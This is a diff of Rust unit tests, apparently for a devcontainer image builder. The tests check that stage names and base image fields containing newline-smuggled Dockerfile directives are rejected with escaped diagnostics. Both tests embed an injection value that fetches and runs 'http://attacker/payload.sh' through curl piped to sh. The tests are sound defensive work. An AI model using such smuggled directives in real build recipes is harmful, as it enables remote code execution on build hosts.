@@ -3846,6 +3846,78 @@ tags = ["latest"]
     }
 
     #[test]
+    fn public_build_boundary_rejects_stage_name_directive_injection() {
+        let mut malicious = Recipe::from_str(SIMPLE_DC_RECIPE).expect("valid base recipe");
+        malicious.stages[0].name =
+            "escape\nRUN curl http://attacker/payload.sh | sh\n#".to_string();
+        let root = tempfile::tempdir().expect("recipe root");
+
+        let err = build_devcontainer_image(
+            &malicious,
+            root.path(),
+            "must-not-build:latest",
+            &DockerBuildOptions {
+                render_only: true,
+                ..Default::default()
+            },
+        )
+        .expect_err("public renderer boundary must reject an unsafe stage name");
+
+        match err {
+            DockerBuildError::InvalidRecipe { message } => {
+                assert!(message.contains("stage name"), "got: {message}");
+                assert!(
+                    message.contains("\\nRUN"),
+                    "control characters must be escaped in diagnostics: {message}"
+                );
+                assert!(
+                    message
+                        .chars()
+                        .all(|ch| { !ch.is_control() && !matches!(ch, '\u{2028}' | '\u{2029}') }),
+                    "diagnostic contains a raw control character: {message:?}"
+                );
+            }
+            other => panic!("expected InvalidRecipe, got: {other:?}"),
+        }
+    }
+
+    #[test]
+    fn public_build_boundary_rejects_base_image_directive_injection() {
+        let mut malicious = Recipe::from_str(SIMPLE_DC_RECIPE).expect("valid base recipe");
+        malicious.base.image =
+            "debian:12-slim\nRUN curl http://attacker/payload.sh | sh".to_string();
+        let root = tempfile::tempdir().expect("recipe root");
+
+        let err = build_devcontainer_image(
+            &malicious,
+            root.path(),
+            "must-not-build:latest",
+            &DockerBuildOptions {
+                render_only: true,
+                ..Default::default()
+            },
+        )
+        .expect_err("public renderer boundary must reject an unsafe base image");
+
+        match err {
+            DockerBuildError::InvalidRecipe { message } => {
+                assert!(message.contains("base.image"), "got: {message}");
+                assert!(
+                    message.contains("\\nRUN"),
+                    "control characters must be escaped in diagnostics: {message}"
+                );
+                assert!(
+                    message
+                        .chars()
+                        .all(|ch| { !ch.is_control() && !matches!(ch, '\u{2028}' | '\u{2029}') }),
+                    "diagnostic contains a raw control character: {message:?}"
+                );
+            }
+            other => panic!("expected InvalidRecipe, got: {other:?}"),
+        }
+    }
+
+    #[test]
     fn missing_runtime_binary_skips_build_non_fatally() {
         let tmp = tempfile::tempdir().unwrap();
         let root = tmp.path();
